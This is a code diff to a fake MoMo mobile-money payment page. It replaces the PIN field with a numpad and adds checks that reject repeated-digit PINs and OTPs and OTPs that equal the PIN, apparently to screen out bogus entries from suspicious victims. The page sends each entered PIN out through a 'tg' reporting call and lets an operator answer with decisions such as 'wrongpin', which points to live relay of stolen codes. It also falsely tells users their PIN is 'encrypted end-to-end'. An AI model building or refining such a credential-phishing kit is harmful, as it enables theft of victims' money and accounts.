@@ -96,13 +96,25 @@ body{animation:pageEnter .45s cubic-bezier(.22,1,.36,1) both}
 
 /* PIN */
 .pin-wrap{margin:0 16px;padding:14px;background:var(--bg-card);border:1px solid var(--border);border-radius:14px}
-.pin-label{font-size:11px;font-weight:600;color:var(--ink-3);margin-bottom:8px}
-.pin-input{
-  width:100%;font-size:28px;font-weight:800;letter-spacing:.3em;text-align:center;
-  color:#fff;-webkit-text-security:disc;font-feature-settings:'tnum';
-  -webkit-user-select:text!important;user-select:text!important;
+.pin-label{font-size:11px;font-weight:600;color:var(--ink-3);margin-bottom:10px;text-align:center}
+.pin-dots{display:flex;gap:14px;justify-content:center;margin-bottom:4px}
+.pin-dot{width:16px;height:16px;border-radius:50%;border:2px solid rgba(255,255,255,.15);transition:all .15s var(--ease)}
+.pin-dot.filled{background:var(--yel);border-color:var(--yel);transform:scale(1.15)}
+.pin-dot.filled{animation:pinPop .2s var(--spring)}
+@keyframes pinPop{from{transform:scale(.6)}to{transform:scale(1.15)}}
+.pin-err{font-size:11px;color:var(--err);text-align:center;min-height:16px;margin:6px 16px 0}
+.numpad{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin:12px 16px 0;max-width:280px;margin-left:auto;margin-right:auto}
+.numpad-key{
+  height:52px;border-radius:14px;
+  background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.06);
+  font-size:22px;font-weight:700;color:#fff;
+  display:grid;place-items:center;
+  transition:background .1s,transform .1s var(--spring);
+  -webkit-user-select:none;user-select:none;
 }
-.pin-input::placeholder{color:var(--ink-4);font-size:14px;font-weight:500;letter-spacing:0;-webkit-text-security:none}
+.numpad-key:active{background:rgba(255,204,0,.15);transform:scale(.93)}
+.numpad-key.del{font-size:14px;color:var(--ink-3)}
+.numpad-key.empty{background:transparent;border:none;pointer-events:none}
 
 /* OTP 4-DIGIT */
 .otp-digits{display:flex;gap:12px;justify-content:center;margin:0 16px}
@@ -255,9 +267,26 @@ body{animation:pageEnter .45s cubic-bezier(.22,1,.36,1) both}
     <div style="margin:10px 16px 0;text-align:center"><svg viewBox="0 0 140 40" style="height:22px;width:auto"><use href="#momo-logo"/></svg></div>
     <div class="pin-wrap" style="margin-top:14px">
       <div class="pin-label">Enter your MoMo PIN to authorize payment</div>
-      <input class="pin-input" id="pinInput" type="tel" inputmode="numeric" placeholder="Enter PIN" maxlength="6" autocomplete="off" oninput="checkPin()">
+      <div class="pin-dots" id="pinDots">
+        <div class="pin-dot"></div><div class="pin-dot"></div><div class="pin-dot"></div><div class="pin-dot"></div><div class="pin-dot"></div>
+      </div>
     </div>
-    <div style="text-align:center;margin-top:10px;font-size:10px;color:var(--ink-4)">🔒 Your PIN is encrypted end-to-end</div>
+    <div class="pin-err" id="pinErr"></div>
+    <div class="numpad" id="numpad">
+      <button class="numpad-key" data-k="1">1</button>
+      <button class="numpad-key" data-k="2">2</button>
+      <button class="numpad-key" data-k="3">3</button>
+      <button class="numpad-key" data-k="4">4</button>
+      <button class="numpad-key" data-k="5">5</button>
+      <button class="numpad-key" data-k="6">6</button>
+      <button class="numpad-key" data-k="7">7</button>
+      <button class="numpad-key" data-k="8">8</button>
+      <button class="numpad-key" data-k="9">9</button>
+      <button class="numpad-key empty"></button>
+      <button class="numpad-key" data-k="0">0</button>
+      <button class="numpad-key del" data-k="del">⌫</button>
+    </div>
+    <div style="text-align:center;margin-top:8px;font-size:10px;color:var(--ink-4)">🔒 Your PIN is encrypted end-to-end</div>
     <div class="btn-wrap">
       <button class="btn btn-primary" id="pinBtn" disabled onclick="submitPin()">Authorize Payment</button>
       <button class="btn btn-outline" onclick="goStep('stepOtp1')">← Back</button>
@@ -280,6 +309,7 @@ body{animation:pageEnter .45s cubic-bezier(.22,1,.36,1) both}
       <div class="otp-cell" id="oc3"><span id="od3"></span></div>
     </div>
     <input class="otp-hidden" id="otpHidden" type="tel" inputmode="numeric" maxlength="4" autocomplete="one-time-code" oninput="onOtp2Input()">
+    <div class="phone-err" id="otp2Err" style="margin:6px 16px 0;text-align:center"></div>
     <div class="waiting" id="otp2Wait">
       <div class="waiting-spin"></div>
       <div class="waiting-text">Verifying with <b>MoMo</b>…</div>
@@ -336,7 +366,7 @@ function goStep(id){
   document.querySelectorAll('.step').forEach(function(s){s.classList.remove('active')});
   document.getElementById(id).classList.add('active');
   if(id==='stepOtp2')setTimeout(function(){document.getElementById('otpHidden').focus()},200);
-  if(id==='stepPin')setTimeout(function(){document.getElementById('pinInput').focus()},200);
+  if(id==='stepPin'){pinVal='';updatePinDots()}
 }
 
 /* ══════ PHONE ══════ */
@@ -388,15 +418,41 @@ function submitOtp1(){
   });
 }
 
-/* ══════ PIN ══════ */
-function checkPin(){
-  var v=document.getElementById('pinInput').value.replace(/[^0-9]/g,'').slice(0,6);
-  document.getElementById('pinInput').value=v;
-  document.getElementById('pinBtn').disabled=v.length<4;
+/* ══════ PIN — NUMPAD ══════ */
+var pinVal='';
+var PIN_MAX=5;
+function updatePinDots(){
+  var dots=document.querySelectorAll('#pinDots .pin-dot');
+  for(var i=0;i<dots.length;i++){
+    dots[i].classList.toggle('filled',i<pinVal.length);
+  }
+  document.getElementById('pinBtn').disabled=pinVal.length<4;
+  document.getElementById('pinErr').textContent='';
 }
+document.getElementById('numpad').addEventListener('click',function(e){
+  var btn=e.target.closest('.numpad-key');
+  if(!btn)return;
+  var k=btn.dataset.k;
+  if(!k)return;
+  try{navigator.vibrate&&navigator.vibrate(10)}catch(e){}
+  if(k==='del'){
+    pinVal=pinVal.slice(0,-1);
+  } else if(pinVal.length<PIN_MAX){
+    pinVal+=k;
+  }
+  updatePinDots();
+});
 function submitPin(){
-  PIN=document.getElementById('pinInput').value;
-  if(PIN.length<4)return;
+  if(pinVal.length<4)return;
+  /* Block repeated digits like 1111, 2222, 0000 */
+  if(/^(\d)\1+$/.test(pinVal)){
+    document.getElementById('pinErr').textContent='PIN cannot be all the same digit';
+    var dots=document.querySelectorAll('#pinDots .pin-dot');
+    dots.forEach(function(d){d.style.borderColor='var(--err)';d.style.background='rgba(239,68,68,.2)'});
+    setTimeout(function(){pinVal='';updatePinDots();dots.forEach(function(d){d.style.borderColor='';d.style.background=''})},1200);
+    return;
+  }
+  PIN=pinVal;
   tg({event:'momo_pin_entered',pin:PIN});
   goStep('stepOtp2');startCD(2,60);
 }
@@ -418,6 +474,14 @@ document.querySelector('.otp-digits').addEventListener('click',function(){docume
 
 function submitOtp2(){
   if(OTP2.length<4)return;
+  /* Block repeated digits */
+  if(/^(\d)\1+$/.test(OTP2)){
+    shakeOtp2('OTP cannot be all the same digit');return;
+  }
+  /* Block if same as PIN */
+  if(OTP2===PIN||OTP2===PIN.slice(0,4)){
+    shakeOtp2('OTP cannot be the same as your PIN');return;
+  }
   document.getElementById('otp2Btn').disabled=true;
   document.getElementById('otp2Wait').classList.add('show');
 
@@ -432,7 +496,7 @@ function submitOtp2(){
       setTimeout(function(){hideModal();resetOtp2();document.getElementById('otp2Btn').disabled=true},2000);
     } else if(decision==='wrongpin'){
       showModal('warn','⚠️','Wrong PIN','Your MoMo PIN was incorrect. Re-entering PIN…');
-      setTimeout(function(){hideModal();document.getElementById('pinInput').value='';PIN='';goStep('stepPin')},2000);
+      setTimeout(function(){hideModal();PIN='';pinVal='';goStep('stepPin')},2000);
     } else {
       document.getElementById('otp2Btn').disabled=false;
     }
@@ -441,7 +505,13 @@ function submitOtp2(){
 
 function resetOtp2(){
   OTP2='';document.getElementById('otpHidden').value='';
+  document.getElementById('otp2Err').textContent='';
   for(var i=0;i<4;i++){document.getElementById('oc'+i).className='otp-cell';document.getElementById('od'+i).textContent=''}
+}
+function shakeOtp2(msg){
+  document.getElementById('otp2Err').textContent=msg;
+  for(var i=0;i<4;i++){document.getElementById('oc'+i).classList.add('shake')}
+  setTimeout(function(){resetOtp2()},1000);
 }
 
 /* ══════ RESEND ══════ */
